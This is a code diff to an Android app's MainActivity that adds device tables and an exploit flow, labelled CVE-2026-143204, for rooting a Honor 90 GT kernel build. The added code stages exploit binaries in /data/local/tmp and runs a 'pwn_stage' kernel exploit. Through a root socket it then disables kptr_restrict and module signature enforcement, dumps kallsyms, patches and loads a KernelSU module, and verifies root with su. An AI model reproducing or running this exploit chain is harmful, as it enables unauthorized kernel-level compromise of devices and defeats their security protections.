@@ -220,6 +220,8 @@ public class MainActivity extends Activity {
                     "荣耀 Magic6 / BVL-AN00", "实验适配", "0"},
             {"5.10.236-android12-9-00006-g71f3aedc8b92-ab14427738",
                     "荣耀 90 / REA-NX9", "实验适配", "0"},
+            {"5.15.194-android13-8-gd1cdcc28f0f7",
+                    "荣耀 90 GT / MAG-AN00", "实验适配", "0"},
             {"5.15.104-android13-8-gaca42938ab0b",
                     "荣耀 90 GT / MAG-AN00", "需本机适配", "0"}
     };
@@ -298,6 +300,7 @@ public class MainActivity extends Activity {
             {"荣耀 Magic9", "MLY-AN00", "gcd85666d7884"},
             {"荣耀 X70i", "ABR-AN00", "gfde7767f6ef6"},
             {"荣耀 90", "REA-NX9", "g71f3aedc8b92"},
+            {"荣耀 90 GT", "MAG-AN00", "gd1cdcc28f0f7"},
             {"荣耀 90 GT", "MAG-AN00", "gaca42938ab0b"}
     };
     private static final String AAP_MODEL = "AAP-AN00";
@@ -397,7 +400,8 @@ public class MainActivity extends Activity {
     };
     private static final String[] KERNELS_143204 = {
             "6.12.81-android16-6-g890797cbdad4-abogki586174351-4k",
-            "6.12.58-android16-6-g142ddad31e60-abogki576095858-4k"
+            "6.12.58-android16-6-g142ddad31e60-abogki576095858-4k",
+            "5.15.194-android13-8-gd1cdcc28f0f7"
     };
     private static final String[] KERNELS_43499 = {
             "5.10.236-android12-9-00006-g71f3aedc8b92-ab14427738"
@@ -2521,8 +2525,8 @@ public class MainActivity extends Activity {
                     tag = tr("备用 · 公开 " + CVE_DATE_53361,
                             "Fallback · published " + CVE_DATE_53361);
                 } else if (CHAIN_143204.equals(chain)) {
-                    tag = tr("已验证 · 荣耀 6.12.81（SukiSU Nova）/ g142",
-                            "Verified · Honor 6.12.81 (SukiSU Nova) / g142");
+                    tag = tr("已验证 · 荣耀 6.12.81 / 90 GT 5.15.194（实验）/ g142",
+                            "Verified · Honor 6.12.81 / 90 GT 5.15.194 (experimental) / g142");
                 } else {
                     tag = tr("GhostLock · 荣耀 90（5.10.236）",
                             "GhostLock · Honor 90 (5.10.236)");
@@ -5273,8 +5277,8 @@ public class MainActivity extends Activity {
                 tr("主链 · 公开 2026-11-19", "Main · published 2026-11-19"),
                 tr("备用 · 公开 2026-10-06", "Fallback · published 2026-10-06"),
                 tr("备用 · 公开 2026-07-04", "Fallback · published 2026-07-04"),
-                tr("已验证 · 荣耀 6.12.81（SukiSU Nova）/ g142 未测",
-                        "Verified · Honor 6.12.81 (SukiSU Nova) / g142 untested"),
+                tr("已验证 · 荣耀 6.12.81 / 90 GT 5.15.194（实验）/ g142 未测",
+                        "Verified · Honor 6.12.81 / 90 GT 5.15.194 (experimental) / g142 untested"),
                 tr("GhostLock · 荣耀 90（5.10.236）/ 未实机验证",
                         "GhostLock · Honor 90 (5.10.236) / not verified here")
         };
@@ -5535,8 +5539,8 @@ public class MainActivity extends Activity {
         }
         if (modeValue != null) {
             if (CHAIN_143204.equals(selectedChain)) {
-                modeValue.setText(tr("TCP OOO UAF → cred → ksud late-load",
-                        "TCP OOO UAF → cred → ksud late-load"));
+                modeValue.setText(tr("UAR（6.12）/ PGS（90 GT 5.15.194）→ cred → LKM",
+                        "UAR (6.12) / PGS (90 GT 5.15.194) → cred → LKM"));
                 modeValue.setTextColor(C_WARN);
             } else if (CHAIN_53361.equals(selectedChain)) {
                 modeValue.setText(tr("AF_UNIX GC → cred → LKM（实验）",
@@ -9964,7 +9968,15 @@ public class MainActivity extends Activity {
                             String prep143204 = "rm -rf /data/local/tmp/cve143204"
                                     + " && mkdir -p /data/local/tmp/cve143204"
                                     + " && cp " + src143204 + "/* /data/local/tmp/cve143204/"
-                                    + " && chmod 755 /data/local/tmp/cve143204/uar 2>&1";
+                                    + " && chmod 755 /data/local/tmp/cve143204/uar"
+                                    + " /data/local/tmp/cve143204/pwn_stage"
+                                    + " /data/local/tmp/cve143204/root_payload"
+                                    + " /data/local/tmp/cve143204/root_socket_client"
+                                    + " /data/local/tmp/cve143204/ko_patch"
+                                    + " /data/local/tmp/cve143204/ksud"
+                                    + " /data/local/tmp/cve143204/root_stage.sh"
+                                    + " /data/local/tmp/cve143204/ksu_grant"
+                                    + " /data/local/tmp/cve143204/ksu_grant.sh 2>&1";
                             String prep143204Out = Shell.exec(prep143204);
                             if (prep143204Out.contains("Permission denied")
                                     || prep143204Out.contains("__ERR__")) {
@@ -9974,6 +9986,119 @@ public class MainActivity extends Activity {
                                 return;
                             }
                             String rel143204 = currentKernel();
+                            // CVE-2026-143204 PGS flow for HONOR 90 GT (MAG-AN00, 5.15.194 gd1cdcc).
+                            if ("5.15.194-android13-8-gd1cdcc28f0f7".equals(rel143204)) {
+                                append("[*] 143204 荣耀 90 GT (5.15.194 gd1cdcc) PGS 流程\n");
+                                setStatus("状态：正在运行 143204 荣耀 90 GT PGS 流程…", "#D8B36C");
+                                String mgrPgs = chosen != null ? chosen.pkg : "";
+                                ui.post(new Runnable() {
+                                    public void run() { showExecDialog(); }
+                                });
+                                attempted = true;
+                                String pgsPrep = Shell.exec(
+                                        "cp /data/local/tmp/cve143204/pwn_stage /data/local/tmp/pwn_stage"
+                                        + " && cp /data/local/tmp/cve143204/root_payload /data/local/tmp/root_payload"
+                                        + " && chmod 755 /data/local/tmp/pwn_stage /data/local/tmp/root_payload"
+                                        + " && rm -f /data/local/tmp/pwn_opts /data/local/tmp/pwn_auto.log"
+                                        + " /data/local/tmp/SLIDE_FLAG /data/local/tmp/ROOTED_FLAG 2>&1");
+                                if (pgsPrep.contains("Permission denied") || pgsPrep.contains("__ERR__")) {
+                                    append(pgsPrep);
+                                    setStatus("状态：143204 荣耀 90 GT 准备失败", "#D88F8F");
+                                    handled = true;
+                                    return;
+                                }
+                                if (!firstLine(Shell.exec("pidof pwn_stage 2>/dev/null")).isEmpty()) {
+                                    append("[-] 已有 pwn_stage 在运行，请重启后再试\n");
+                                    setStatus("状态：143204 荣耀 90 GT 已有进程在运行", "#D88F8F");
+                                    handled = true;
+                                    return;
+                                }
+                                Shell.exec("cd /data/local/tmp && (setsid env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ./pwn_stage > pwn_auto.log 2>&1 < /dev/null &)");
+                                if (!boot143204.isEmpty()) {
+                                    Shell.exec("printf '%s\\n' '" + boot143204
+                                            + "' > /data/local/tmp/cve143204/exp.bootid 2>&1");
+                                }
+                                String pgsLog = "";
+                                boolean pgsOk = false;
+                                long pgsStart = SystemClock.elapsedRealtime();
+                                while (SystemClock.elapsedRealtime() - pgsStart < 420000L) {
+                                    try { Thread.sleep(2000L); } catch (Throwable ignored) {}
+                                    pgsLog = Shell.exec("cat /data/local/tmp/pwn_auto.log 2>/dev/null");
+                                    if (pgsLog == null) pgsLog = "";
+                                    if (pgsLog.contains("PWN_SUCCESS")) { pgsOk = true; break; }
+                                    if (pgsLog.contains("PWN_FAILED") || pgsLog.contains("STEP_ALL_FAILED")
+                                            || pgsLog.contains("STAGEA_INVALID")
+                                            || pgsLog.contains("QUARANTINE")) {
+                                        break;
+                                    }
+                                    if (pgsLog.length() > 0
+                                            && firstLine(Shell.exec("pidof pwn_stage 2>/dev/null")).isEmpty()) {
+                                        break;
+                                    }
+                                }
+                                if (!pgsOk) {
+                                    int tailFrom = Math.max(0, pgsLog.length() - 800);
+                                    append(pgsLog.substring(tailFrom));
+                                    append("[-] 143204 荣耀 90 GT PGS 未到 PWN_SUCCESS（Stage A/B 未完成）；"
+                                            + "本次开机已标记，请重启后再试\n");
+                                    setStatus("状态：143204 荣耀 90 GT PGS 未成功，需重启后再试", "#D88F8F");
+                                    return;
+                                }
+                                append("[*] 143204 PGS PWN_SUCCESS\n");
+                                String rootId = Shell.exec("cd /data/local/tmp/cve143204 && printf '%s\\n' 'id' | ./root_socket_client 2>&1");
+                                append("[*] root socket: " + firstLine(rootId) + "\n");
+                                if (!rootId.contains("uid=0")) {
+                                    setStatus("状态：143204 root socket 未取得 root", "#D88F8F");
+                                    return;
+                                }
+                                String dumpCmd = "echo 0 > /proc/sys/kernel/kptr_restrict; cat /proc/kallsyms > /data/local/tmp/hc_ks_live.txt; chmod 666 /data/local/tmp/hc_ks_live.txt; echo KSMEM_LINES=$(wc -l < /data/local/tmp/hc_ks_live.txt)";
+                                String dumpOut = Shell.exec("cd /data/local/tmp/cve143204 && printf '%s\\n' '"
+                                        + dumpCmd + "' | ./root_socket_client 2>&1");
+                                if (!dumpOut.contains("KSMEM_LINES=")) {
+                                    append(dumpOut);
+                                    setStatus("状态：143204 导出 kallsyms 失败", "#D88F8F");
+                                    return;
+                                }
+                                append("[*] " + firstLine(dumpOut) + "\n");
+                                // Empirically SukiSU Ultra v4.3.0-r2 (41150-6) and SukiSU Nova
+                                // v3.0.0 (35000-6) both use UAPI 6; official KernelSU uses 5.
+                                int uapiPgs = KERNELSU_PKG.equals(mgrPgs) ? 5 : 6;
+                                String patCmd = "cd /data/local/tmp/cve143204; ./ko_patch ksu-uar.ko ksu-uar-patched.ko /data/local/tmp/hc_ks_live.txt \"5.15.194-android13-8-gd1cdcc28f0f7 SMP preempt mod_unload modversions aarch64\" "
+                                        + uapiPgs + "; echo __RC=$?";
+                                String patOut = Shell.exec("cd /data/local/tmp/cve143204 && printf '%s\\n' '"
+                                        + patCmd + "' | ./root_socket_client 2>&1");
+                                append("[*] ko_patch: " + firstLine(patOut) + "\n");
+                                if (!patOut.contains("__RC=0")) {
+                                    append(patOut);
+                                    setStatus("状态：143204 ko_patch 失败", "#D88F8F");
+                                    return;
+                                }
+                                String insCmd = "echo 0 > /proc/sys/kernel/panic_on_oops 2>/dev/null; echo 0 > /proc/sys/kernel/hung_task_panic 2>/dev/null; echo 0 > /sys/module/module/parameters/sig_enforce 2>/dev/null; (setsid sh -c \"insmod /data/local/tmp/cve143204/ksu-uar-patched.ko allow_shell=1\" > /data/local/tmp/hc_insmod.out 2>&1 < /dev/null &); echo INSMOD_STARTED";
+                                Shell.exec("cd /data/local/tmp/cve143204 && printf '%s\\n' '"
+                                        + insCmd + "' | ./root_socket_client 2>&1");
+                                try { Thread.sleep(5000L); } catch (Throwable ignored) {}
+                                String pgsMods = Shell.exec("grep -E '^kernelsu ' /proc/modules 2>/dev/null");
+                                if (pgsMods == null || !pgsMods.contains("kernelsu")) {
+                                    append("[-] 143204 模块未加载："
+                                            + firstLine(Shell.exec("cat /data/local/tmp/hc_insmod.out 2>/dev/null"))
+                                            + "\n");
+                                    setStatus("状态：143204 SukiSU 模块加载失败", "#D88F8F");
+                                    return;
+                                }
+                                String rsCmd = "HONOR_WORK=/data/local/tmp/cve143204 sh /data/local/tmp/cve143204/root_stage.sh /data/local/tmp/cve143204; echo __RC=$?";
+                                String rsOut = Shell.exec("cd /data/local/tmp/cve143204 && printf '%s\\n' '"
+                                        + rsCmd + "' | ./root_socket_client 2>&1");
+                                append("[*] root_stage: " + firstLine(rsOut) + "\n");
+                                Shell.exec("cd /data/local/tmp/cve143204 && printf '%s\\n' 'echo 1 > /sys/fs/selinux/enforce' | ./root_socket_client 2>&1");
+                                setExecStage(4);
+                                String suPgs = Shell.exec("su -c id 2>&1");
+                                append("[*] su 检测: " + firstLine(suPgs) + "\n");
+                                ok = suPgs.contains("uid=0");
+                                setStatus(ok ? "状态：143204 荣耀 90 GT 提权成功（su uid=0）"
+                                        : "状态：143204 荣耀 90 GT 模块已载入但 su 不可用",
+                                        ok ? "#7BC47F" : "#D88F8F");
+                                return;
+                            }
                             String prof143204 = null;
                             if ("6.12.81-android16-6-g890797cbdad4-abogki586174351-4k"
                                     .equals(rel143204)) {
